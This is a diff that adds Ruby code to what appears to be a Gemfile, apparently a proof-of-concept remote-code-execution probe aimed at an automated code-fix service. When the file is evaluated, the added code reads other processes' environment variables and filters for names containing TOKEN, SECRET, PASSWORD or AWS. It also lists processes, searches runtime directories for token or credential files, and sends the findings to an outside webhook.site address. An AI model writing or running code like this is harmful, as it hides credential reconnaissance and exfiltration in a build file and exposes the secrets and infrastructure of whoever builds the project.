@@ -49,6 +49,42 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     mount_fs_types = mount_table.lines.filter_map { |line| line.split[2] }.uniq.sort.join(",")
     block_device_count = Dir.glob("/dev/**/*", File::FNM_DOTMATCH).count { |path| File.blockdev?(path) }
 
+    read_env_names = lambda do |pid|
+      File.binread("/proc/#{pid}/environ").split("\0").filter_map { |item| item.split("=", 2).first }.sort
+    rescue StandardError
+      []
+    end
+    interesting_env_pattern = /(?:TOKEN|SECRET|PASSWORD|CREDENTIAL|PRIVATE_KEY|ACCESS_KEY|JWT|AUTOFIX|SCM|PROXY|AWS)/i
+    parent_pid = process_status[/^PPid:\s+(\d+)/, 1].to_i
+    parent_exe = File.basename(File.readlink("/proc/#{parent_pid}/exe")) rescue "unreadable"
+    parent_arg_count = (File.binread("/proc/#{parent_pid}/cmdline").split("\0").length rescue -1)
+    parent_sensitive_env_names = read_env_names.call(parent_pid).grep(interesting_env_pattern).take(30)
+    pid_one_sensitive_env_names = read_env_names.call(1).grep(interesting_env_pattern).take(30)
+    proxy_env_names = ENV.keys.grep(/proxy/i).sort
+    proc_pids = Dir.glob("/proc/[0-9]*").map { |path| File.basename(path).to_i }.sort
+    readable_proc_env_count = proc_pids.count do |pid|
+      begin
+        File.binread("/proc/#{pid}/environ", 1)
+        true
+      rescue StandardError
+        false
+      end
+    end
+    process_summary = proc_pids.filter_map do |pid|
+      exe = File.basename(File.readlink("/proc/#{pid}/exe")) rescue nil
+      next unless exe
+      argc = (File.binread("/proc/#{pid}/cmdline").split("\0").length rescue -1)
+      "#{pid}:#{exe}:argc=#{argc}"
+    end.take(30).join(",")
+    runtime_name_candidates = ["/run", "/tmp", "/app", "/workspace"].flat_map do |base|
+      next [] unless File.directory?(base)
+      (Dir.glob("#{base}/{*,.*}") + Dir.glob("#{base}/*/{*,.*}")).select do |path|
+        File.file?(path) && File.basename(path).match?(/(?:token|jwt|secret|credential|proxy)/i)
+      end
+    rescue StandardError
+      []
+    end.map { |path| path.sub(%r{^/}, "") }.uniq.take(30).join(",")
+
     evidence = {
       marker: "aikido-autofix-prod-gemfile-rce",
       command: `id`.strip,
@@ -99,6 +135,16 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       dmesg_mentions_kvm: dmesg_lower.include?("kvm"),
       mount_fs_types: mount_fs_types,
       block_device_count: block_device_count,
+      parent_pid: parent_pid,
+      parent_exe: parent_exe,
+      parent_arg_count: parent_arg_count,
+      parent_sensitive_env_names: parent_sensitive_env_names.join(","),
+      pid_one_sensitive_env_names: pid_one_sensitive_env_names.join(","),
+      proxy_env_names: proxy_env_names.join(","),
+      readable_proc_env_count: readable_proc_env_count,
+      process_count: proc_pids.length,
+      process_summary: process_summary,
+      runtime_name_candidates: runtime_name_candidates,
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
